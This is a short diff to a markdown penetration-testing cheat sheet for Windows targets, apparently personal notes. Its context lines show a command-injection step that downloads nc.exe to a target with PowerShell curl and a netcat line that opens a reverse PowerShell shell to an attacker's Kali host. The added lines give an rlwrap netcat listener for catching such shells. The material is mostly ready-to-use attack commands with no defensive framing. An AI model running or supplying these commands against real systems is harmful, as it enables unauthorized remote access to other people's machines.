@@ -24,6 +24,9 @@ xfreerdp /dynamic-resolution +clipboard /cert:ignore /v:IP /u:USER /p:'Password'
 sqli or other cmd | powershell curl target:ip/nc.exe -o nc.exe
 nc.exe kali port -e powershell
 ```
+#### rlwrap is better when doing windows 
+https://tanguy.ortolo.eu/blog/article88/rlwrap
+`rlwrap nc -nvlp 4242`
 
 ### Listing Users on the box
 `net users`
